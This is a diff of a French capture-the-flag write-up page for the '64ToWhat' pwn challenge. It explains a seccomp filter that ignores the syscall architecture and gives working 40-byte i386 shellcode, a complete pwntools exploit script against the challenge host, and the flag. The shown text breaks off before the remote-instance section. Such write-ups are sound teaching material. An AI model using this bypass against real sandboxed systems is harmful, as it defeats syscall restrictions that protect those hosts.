@@ -79,7 +79,8 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>64ToWhat</h1>
-      <p class="article-deck">Un filtre seccomp qui vérifie les numéros de syscall sans vérifier l’architecture : un shellcode i386 de 40 octets passe par int 0x80.</p>
+      <p class="article-deck" data-lang-deck="fr">Un filtre seccomp qui vérifie les numéros de syscall sans vérifier l’architecture : un shellcode i386 de 40 octets passe par int 0x80.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>The challenge runs on a Docker instance launched through the API (challengeid: 90). Once the instance was up, it gave us the host imwtgphbw7oybhi1386g4n-pwn-64towhat.instances.bsides.shellmates.club:443 with conntype: tcp, and…</p>
       <div class="article-meta">
         <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>7 min read</span>
         <span class="meta-item">challenge by <strong>t4k1</strong></span>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-de-la-source">2. Analyse de la source</a><ul class="toc-list"><li><a href="#le-filtre-seccomp">Le filtre seccomp</a></li></ul></li><li><a href="#3-lastuce-passer-par-labi-32-bits-avec-int-0x80">3. L&rsquo;astuce : passer par l&rsquo;ABI 32 bits avec int 0x80</a><ul class="toc-list"><li><a href="#contrainte-des-pointeurs-32-bits">Contrainte des pointeurs 32 bits</a></li></ul></li><li><a href="#4-construire-40-octets-de-shellcode">4. Construire 40 octets de shellcode</a></li><li><a href="#5-exploit-et-execution">5. Exploit et exécution</a></li><li><a href="#6-erreurs-classiques-et-lecons">6. Erreurs classiques et leçons</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-page-rwx-et-quarante-octets">Une page RWX et quarante octets</a></li><li><a href="#un-filtre-seccomp-qui-ne-regarde-que-le-numero">Un filtre seccomp qui ne regarde que le numéro</a></li><li><a href="#passer-par-labi-i386-avec-int-0x80">Passer par l&rsquo;ABI i386 avec int 0x80</a></li><li><a href="#construire-le-shellcode-au-bit-pres">Construire le shellcode au bit près</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#test-local-et-instance-distante">Test local et instance distante</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-one-rwx-page-and-forty-bytes">One RWX page and forty bytes</a></li><li><a href="#en-a-seccomp-filter-that-only-looks-at-the-syscall-number">A seccomp filter that only looks at the syscall number</a></li><li><a href="#en-switching-to-the-i386-abi-with-int-0x80">Switching to the i386 ABI with int 0x80</a></li><li><a href="#en-building-the-shellcode-byte-by-byte">Building the shellcode byte by byte</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-local-test-and-remote-instance">Local test and remote instance</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-de-la-source">2. Analyse de la source</a><ul class="toc-list"><li><a href="#le-filtre-seccomp">Le filtre seccomp</a></li></ul></li><li><a href="#3-lastuce-passer-par-labi-32-bits-avec-int-0x80">3. L&rsquo;astuce : passer par l&rsquo;ABI 32 bits avec int 0x80</a><ul class="toc-list"><li><a href="#contrainte-des-pointeurs-32-bits">Contrainte des pointeurs 32 bits</a></li></ul></li><li><a href="#4-construire-40-octets-de-shellcode">4. Construire 40 octets de shellcode</a></li><li><a href="#5-exploit-et-execution">5. Exploit et exécution</a></li><li><a href="#6-erreurs-classiques-et-lecons">6. Erreurs classiques et leçons</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-page-rwx-et-quarante-octets">Une page RWX et quarante octets</a></li><li><a href="#un-filtre-seccomp-qui-ne-regarde-que-le-numero">Un filtre seccomp qui ne regarde que le numéro</a></li><li><a href="#passer-par-labi-i386-avec-int-0x80">Passer par l&rsquo;ABI i386 avec int 0x80</a></li><li><a href="#construire-le-shellcode-au-bit-pres">Construire le shellcode au bit près</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#test-local-et-instance-distante">Test local et instance distante</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-one-rwx-page-and-forty-bytes">One RWX page and forty bytes</a></li><li><a href="#en-a-seccomp-filter-that-only-looks-at-the-syscall-number">A seccomp filter that only looks at the syscall number</a></li><li><a href="#en-switching-to-the-i386-abi-with-int-0x80">Switching to the i386 ABI with int 0x80</a></li><li><a href="#en-building-the-shellcode-byte-by-byte">Building the shellcode byte by byte</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-local-test-and-remote-instance">Local test and remote instance</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,28 +111,14 @@
     <button class="flag-copy" type="button" data-copy="shellmates{r3tf_t0_0x23_0ld_sch00l_sysc4lls}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <ul>
-<li><strong>ID :</strong> 90</li>
-<li><strong>Type :</strong> docker (500 pts, instance à lancer via l&rsquo;API)</li>
-<li><strong>Hôte obtenu :</strong> <code>imwtgphbw7oybhi1386g4n-pwn-64towhat.instances.bsides.shellmates.club:443</code> (TLS, <code>conn_type: tcp</code>)</li>
-</ul>
-<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
+      <div class="article-body" data-lang-body="fr">
 <blockquote>
-<p>One shellcode to rule them all.
-The flag is in <code>flag.txt</code>.</p>
+<p><em>One shellcode to rule them all.</em><br>
+<em>The flag is in <code>flag.txt</code>.</em></p>
 </blockquote>
-<p>Le programme lit 40 octets de shellcode, installe un filtre <strong>seccomp</strong>, puis
-saute dans notre code. Le but est de lire <code>flag.txt</code> alors que les appels
-système classiques sont interdits.</p>
-<p>L&rsquo;instance Docker se lance via l&rsquo;API :</p>
-<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>POST<span class="w"> </span>/api/v1/container<span class="w"> </span><span class="s1">&#39;{&quot;challenge_id&quot;:90}&#39;</span>
-python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>GET<span class="w"> </span><span class="s1">&#39;/api/v1/docker_status?challenge_id=90&#39;</span></code></pre></div>
-<p>La réponse indique <code>host</code>, <code>port: 443</code>, <code>conn_type: tcp</code>. Le port 443 est en
-réalité exposé en TLS (comme souvent sur cette plateforme) : on se connecte
-avec <code>ncat --ssl-verify &lt;host&gt; 443</code> ou avec pwntools <code>remote(host, 443,
-ssl=True)</code>.</p>
-<h2 id="2-analyse-de-la-source">2. Analyse de la source</h2>
+<p>Le challenge se joue sur une instance Docker à lancer via l&rsquo;API (<code>challenge_id: 90</code>). Une fois l&rsquo;instance obtenue, on nous donnait l&rsquo;hôte <code>imwtgphbw7oybhi1386g4n-pwn-64towhat.instances.bsides.shellmates.club:443</code> avec <code>conn_type: tcp</code>, et l&rsquo;archive <code>dist.zip</code> contenait <code>main.c</code> ainsi que le binaire <code>chall</code>. Le programme lit 40 octets de shellcode, installe un filtre seccomp, puis saute dans notre code. Mission : lire <code>flag.txt</code> alors que les appels système classiques sont bloqués.</p>
+<h2 id="une-page-rwx-et-quarante-octets">Une page RWX et quarante octets</h2>
+<p>Le code du binaire est court et sans détour :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="cp">#define CODE    0x40404000</span>
 <span class="cp">#define PAGE    0x1000</span>
 <span class="cp">#define SC_SIZE 0x28</span>
@@ -144,12 +130,9 @@ ssl=True)</code>.</p>
 
 <span class="n">sandbox</span><span class="p">();</span>
 <span class="p">((</span><span class="kt">void</span><span class="w"> </span><span class="p">(</span><span class="o">*</span><span class="p">)(</span><span class="kt">void</span><span class="p">))</span><span class="n">code</span><span class="p">)();</span></code></pre></div>
-<ul>
-<li>On dispose d&rsquo;une page RWX à l&rsquo;adresse fixe <code>0x40404000</code>.</li>
-<li>On peut envoyer au plus <code>0x28</code> = <strong>40 octets</strong> de shellcode.</li>
-<li>Ensuite le filtre seccomp s&rsquo;applique avant de sauter dans la page.</li>
-</ul>
-<h3 id="le-filtre-seccomp">Le filtre seccomp</h3>
+<p>Trois choses sont à retenir : la page de code est mappée en RWX à l&rsquo;adresse fixe <code>0x40404000</code>, on dispose d&rsquo;au plus <code>0x28</code> = <strong>40 octets</strong> de shellcode, et le filtre seccomp est appliqué juste avant le saut dans la page.</p>
+<h2 id="un-filtre-seccomp-qui-ne-regarde-que-le-numero">Un filtre seccomp qui ne regarde que le numéro</h2>
+<p>Le filtre construit une liste noire de numéros d&rsquo;appels système :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">struct</span><span class="w"> </span><span class="nc">sock_filter</span><span class="w"> </span><span class="n">filter</span><span class="p">[]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="n">BPF_STMT</span><span class="p">(</span><span class="n">BPF_LD</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_W</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_ABS</span><span class="p">,</span><span class="w"> </span><span class="n">offsetof</span><span class="p">(</span><span class="k">struct</span><span class="w"> </span><span class="nc">seccomp_data</span><span class="p">,</span><span class="w"> </span><span class="n">nr</span><span class="p">)),</span>
 <span class="w">    </span><span class="n">BPF_JUMP</span><span class="p">(</span><span class="n">BPF_JMP</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_JGE</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="mh">0x40000000</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">),</span><span class="w">   </span><span class="cm">/* no x32 ABI */</span>
@@ -162,24 +145,19 @@ ssl=True)</code>.</p>
 <span class="w">    </span><span class="p">...</span>
 <span class="w">    </span><span class="n">BPF_STMT</span><span class="p">(</span><span class="n">BPF_RET</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="n">SECCOMP_RET_ALLOW</span><span class="p">),</span>
 <span class="p">};</span></code></pre></div>
-<p>Le macro <code>DENY(n)</code> génère :</p>
+<p>La macro <code>DENY(n)</code> génère une comparaison puis un retour immédiat :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">BPF_JUMP</span><span class="p">(</span><span class="n">BPF_JMP</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_JEQ</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="n">nr</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">),</span>
 <span class="n">BPF_STMT</span><span class="p">(</span><span class="n">BPF_RET</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">BPF_K</span><span class="p">,</span><span class="w"> </span><span class="n">SECCOMP_RET_KILL_PROCESS</span><span class="p">)</span></code></pre></div>
-<p>Donc si le numéro de syscall vaut <code>nr</code>, on saute sur <code>KILL_PROCESS</code> ;
-sinon on saute la ligne suivante et on continue. Le filtre :</p>
+<p>Autrement dit, si le numéro d&rsquo;appel vaut <code>nr</code>, on saute sur <code>KILL_PROCESS</code>, sinon on saute la ligne suivante et on continue. Le filtre :</p>
 <ol>
 <li>charge <code>seccomp_data.nr</code> ;</li>
 <li>tue si <code>nr &gt;= 0x40000000</code> (blocage de l&rsquo;ABI x32 qui utilise ce bit) ;</li>
-<li>tue pour une liste de numéros x86_64 (read=0, open=2, execve=59, etc.) ;</li>
-<li>autorise tout le reste (<code>SECCOMP_RET_ALLOW</code>).</li>
+<li>tue pour une liste de numéros x86_64 (<code>read=0</code>, <code>open=2</code>, <code>execve=59</code>, etc.) ;</li>
+<li>autorise tout le reste avec <code>SECCOMP_RET_ALLOW</code>.</li>
 </ol>
-<p><strong>Le point faible :</strong> le filtre ne vérifie jamais <code>seccomp_data.arch</code> et ne
-liste que des numéros de l&rsquo;ABI <strong>x86_64</strong>.</p>
-<h2 id="3-lastuce-passer-par-labi-32-bits-avec-int-0x80">3. L&rsquo;astuce : passer par l&rsquo;ABI 32 bits avec <code>int 0x80</code></h2>
-<p>Depuis un processus 64 bits, l&rsquo;instruction <code>int 0x80</code> déclenche l&rsquo;ancien
-mécanisme d&rsquo;appel système <strong>i386 32 bits</strong>. Le noyau utilise alors la table
-des numéros 32 bits, et <code>seccomp_data.nr</code> contient ce numéro 32 bits.</p>
-<p>Or les numéros 32 bits diffèrent des numéros 64 bits :</p>
+<p>Le point faible est net : <strong>le filtre ne vérifie jamais <code>seccomp_data.arch</code></strong> et ne liste que des numéros de l&rsquo;ABI <strong>x86_64</strong>. Tout le reste de la table des appels système lui échappe.</p>
+<h2 id="passer-par-labi-i386-avec-int-0x80">Passer par l&rsquo;ABI i386 avec <code>int 0x80</code></h2>
+<p>Depuis un processus 64 bits, l&rsquo;instruction <code>int 0x80</code> déclenche l&rsquo;ancien mécanisme d&rsquo;appel système <strong>i386 32 bits</strong>. Le noyau utilise alors la table des numéros 32 bits, et <code>seccomp_data.nr</code> contient ce numéro 32 bits. Or les numéros diffèrent complètement de ceux de x86_64 :</p>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -211,25 +189,10 @@ des numéros 32 bits, et <code>seccomp_data.nr</code> contient ce numéro 32 bit
 </tr>
 </tbody>
 </table></div>
-<p>Le check <code>nr &gt;= 0x40000000</code> ne pose pas de problème (5, 3, 187 sont petits)
-et aucun de ces numéros n&rsquo;apparaît dans la liste <code>DENY(...)</code>. On peut donc
-ouvrir et lire le fichier via <code>int 0x80</code>.</p>
-<h3 id="contrainte-des-pointeurs-32-bits">Contrainte des pointeurs 32 bits</h3>
-<p>En ABI i386, les arguments sont des registres 32 bits (<code>ebx</code>, <code>ecx</code>, <code>edx</code>,
-<code>esi</code>). Les adresses de la pile (<code>0x7fff...</code>) ou de la libc ne tiennent pas
-dans 32 bits. Heureusement, notre page de code est à <code>0x40404000</code>, une
-adresse 32 bits valide et accessible en lecture/écriture/exécution ! On peut
-y placer :</p>
-<ul>
-<li>la chaîne <code>"flag.txt"</code> à l&rsquo;offset 32, soit <code>0x40404020</code> ;</li>
-<li>le buffer de sortie inutile si on utilise <code>sendfile</code> (qui écrit
-  directement du fd du fichier vers stdout).</li>
-</ul>
-<h2 id="4-construire-40-octets-de-shellcode">4. Construire 40 octets de shellcode</h2>
-<p>Le budget est de 40 octets pile, chaîne comprise. On place le code sur 32
-octets puis <code>"flag.txt"</code> sur 8 octets à l&rsquo;offset 32. La page étant
-<code>mmap</code>ée anonyme (remplie de zéros), l&rsquo;octet juste après nos 40 octets vaut
-déjà <code>0</code> : la chaîne est donc bien terminée par un NUL sans avoir à l&rsquo;envoyer.</p>
+<p>Le test <code>nr &gt;= 0x40000000</code> ne gêne pas (5, 3 et 187 sont petits) et aucun de ces numéros n&rsquo;apparaît dans les <code>DENY(...)</code>. On peut donc ouvrir et lire le fichier via <code>int 0x80</code>.</p>
+<p>Il reste une contrainte de taille : en ABI i386, les arguments sont des registres 32 bits (<code>ebx</code>, <code>ecx</code>, <code>edx</code>, <code>esi</code>). Les adresses de la pile (<code>0x7fff...</code>) ou de la libc ne tiennent pas dans 32 bits et seraient tronquées. Heureusement, notre page de code est justement mappée à <code>0x40404000</code>, une adresse 32 bits valide et accessible en lecture, écriture et exécution. On peut donc y placer la chaîne <code>"flag.txt"</code> à l&rsquo;offset 32, soit <code>0x40404020</code>.</p>
+<h2 id="construire-le-shellcode-au-bit-pres">Construire le shellcode au bit près</h2>
+<p>Le budget est de 40 octets pile, chaîne comprise. On place le code sur 32 octets puis <code>"flag.txt"</code> sur 8 octets à l&rsquo;offset 32. La page étant <code>mmap</code>ée anonyme, elle est remplie de zéros : l&rsquo;octet juste après nos 40 octets vaut déjà <code>0</code>, donc la chaîne est terminée par un NUL sans qu&rsquo;on ait à l&rsquo;envoyer.</p>
 <div class="code-block" data-lang="asm"><div class="code-head"><span class="code-lang">asm</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="c1">; --- open(&quot;flag.txt&quot;, O_RDONLY) via i386 ---</span>
 <span class="nf">push</span><span class="w"> </span><span class="mi">5</span>
 <span class="nf">pop</span><span class="w">  </span><span class="no">rax</span><span class="w">              </span><span class="c1">; eax = 5 (SYS_open i386)</span>
@@ -250,7 +213,7 @@ déjà <code>0</code> : la chaîne est donc bien terminée par un NUL sans avoir
 
 <span class="c1">; --- données à l&#39;offset 32 (0x40404020) ---</span>
 <span class="nf">db</span><span class="w"> </span><span class="err">&quot;</span><span class="no">flag.txt</span><span class="err">&quot;</span></code></pre></div>
-<p>Détail des tailles :</p>
+<p>Le décompte des octets tombe juste :</p>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -317,53 +280,307 @@ déjà <code>0</code> : la chaîne est donc bien terminée par un NUL sans avoir
 </tr>
 </tbody>
 </table></div>
-<p>Après le <code>sendfile</code>, l&rsquo;exécution continue dans les octets de <code>"flag.txt"</code> et
-le programme plante (SIGSEGV), mais ce n&rsquo;est pas grave : <code>stdout</code> est non
-bufferisé (<code>setvbuf(stdout, NULL, _IONBF, 0)</code>) et le flag a déjà été envoyé.</p>
-<h2 id="5-exploit-et-execution">5. Exploit et exécution</h2>
-<p>Le script final est dans <code>challenges/pwn/64towhat/solve.py</code> :</p>
-<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">sc</span>  <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x6a\x05\x58</span><span class="s1">&#39;</span>                 <span class="c1"># push 5; pop rax</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xbb\x20\x40\x40\x40</span><span class="s1">&#39;</span>         <span class="c1"># mov ebx, 0x40404020</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xc9</span><span class="s1">&#39;</span>                     <span class="c1"># xor ecx, ecx</span>
+<p>Après le <code>sendfile</code>, l&rsquo;exécution continue dans les octets de <code>"flag.txt"</code> et le programme plante (SIGSEGV), mais ce n&rsquo;est pas grave : <code>stdout</code> est non bufferisé (<code>setvbuf(stdout, NULL, _IONBF, 0)</code>) et le flag a déjà été envoyé.</p>
+<h2 id="le-script-complet">Le script complet</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">Exploit 64ToWhat (pwn, BSides Algiers 2k26) — contournement seccomp par int 0x80.</span>
+
+<span class="sd">Le filtre seccomp blackliste les numéros de syscall x86_64 (open=2, read=0, ...)</span>
+<span class="sd">mais ne vérifie pas seccomp_data.arch. En passant par l&#39;ABI 32 bits (int 0x80),</span>
+<span class="sd">open devient 5, read devient 3, sendfile devient 187 : aucun n&#39;est bloqué.</span>
+
+<span class="sd">Usage:</span>
+<span class="sd">  python3 solve.py local</span>
+<span class="sd">  python3 solve.py &lt;host&gt;:443 tls</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+
+<span class="c1"># Page RWX à 0x40404000 (CODE). Le code fait 32 octets et &quot;flag.txt&quot; est placé</span>
+<span class="c1"># à l&#39;offset 32 (0x40404020), soit 40 octets au total (SC_SIZE).</span>
+<span class="n">sc</span>  <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x6a\x05\x58</span><span class="s1">&#39;</span>                 <span class="c1"># push 5; pop rax           (i386 SYS_open = 5)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xbb\x20\x40\x40\x40</span><span class="s1">&#39;</span>         <span class="c1"># mov ebx, 0x40404020       (&quot;flag.txt&quot;)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xc9</span><span class="s1">&#39;</span>                     <span class="c1"># xor ecx, ecx              (O_RDONLY)</span>
 <span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xd2</span><span class="s1">&#39;</span>                     <span class="c1"># xor edx, edx</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xcd\x80</span><span class="s1">&#39;</span>                     <span class="c1"># int 0x80 (open)</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x89\xc1</span><span class="s1">&#39;</span>                     <span class="c1"># mov ecx, eax</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x6a\x01\x5b</span><span class="s1">&#39;</span>                 <span class="c1"># push 1; pop rbx</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xd2</span><span class="s1">&#39;</span>                     <span class="c1"># xor edx, edx</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xbe\x00\x01\x00\x00</span><span class="s1">&#39;</span>         <span class="c1"># mov esi, 0x100</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xc0\xb0\xbb</span><span class="s1">&#39;</span>             <span class="c1"># xor eax,eax; mov al,0xbb</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xcd\x80</span><span class="s1">&#39;</span>                     <span class="c1"># int 0x80 (sendfile)</span>
-<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;flag.txt&#39;</span>
-<span class="k">assert</span> <span class="nb">len</span><span class="p">(</span><span class="n">sc</span><span class="p">)</span> <span class="o">==</span> <span class="mi">40</span></code></pre></div>
-<p>Test local avec un <code>flag.txt</code> factice :</p>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xcd\x80</span><span class="s1">&#39;</span>                     <span class="c1"># int 0x80                  open()</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x89\xc1</span><span class="s1">&#39;</span>                     <span class="c1"># mov ecx, eax              (fd)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x6a\x01\x5b</span><span class="s1">&#39;</span>                 <span class="c1"># push 1; pop rbx           (stdout)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xd2</span><span class="s1">&#39;</span>                     <span class="c1"># xor edx, edx              (offset = NULL)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xbe\x00\x01\x00\x00</span><span class="s1">&#39;</span>         <span class="c1"># mov esi, 0x100            (count)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x31\xc0\xb0\xbb</span><span class="s1">&#39;</span>             <span class="c1"># xor eax, eax; mov al, 0xbb (i386 SYS_sendfile = 187)</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\xcd\x80</span><span class="s1">&#39;</span>                     <span class="c1"># int 0x80                  sendfile()</span>
+<span class="n">sc</span> <span class="o">+=</span> <span class="sa">b</span><span class="s1">&#39;flag.txt&#39;</span>                      <span class="c1"># offset 32 -&gt; 0x40404020</span>
+<span class="k">assert</span> <span class="nb">len</span><span class="p">(</span><span class="n">sc</span><span class="p">)</span> <span class="o">==</span> <span class="mi">40</span><span class="p">,</span> <span class="nb">len</span><span class="p">(</span><span class="n">sc</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">target</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="k">else</span> <span class="s1">&#39;local&#39;</span>
+    <span class="n">tls</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">2</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span> <span class="o">==</span> <span class="s1">&#39;tls&#39;</span>
+    <span class="k">if</span> <span class="n">target</span> <span class="o">==</span> <span class="s1">&#39;local&#39;</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="s1">&#39;./chall&#39;</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)))</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">host</span><span class="p">,</span> <span class="n">port</span> <span class="o">=</span> <span class="n">target</span><span class="o">.</span><span class="n">rsplit</span><span class="p">(</span><span class="s1">&#39;:&#39;</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>
+        <span class="c1"># L&#39;instance Docker expose du TLS sur le port 443 (conn_type tcp).</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="nb">int</span><span class="p">(</span><span class="n">port</span><span class="p">),</span> <span class="n">ssl</span><span class="o">=</span><span class="n">tls</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">sc</span><span class="p">)</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span>
+    <span class="n">sys</span><span class="o">.</span><span class="n">stdout</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="n">data</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s1">&#39;replace&#39;</span><span class="p">))</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">&#39;__main__&#39;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="test-local-et-instance-distante">Test local et instance distante</h2>
+<p>Pour l&rsquo;instance Docker, il faut d&rsquo;abord la lancer :</p>
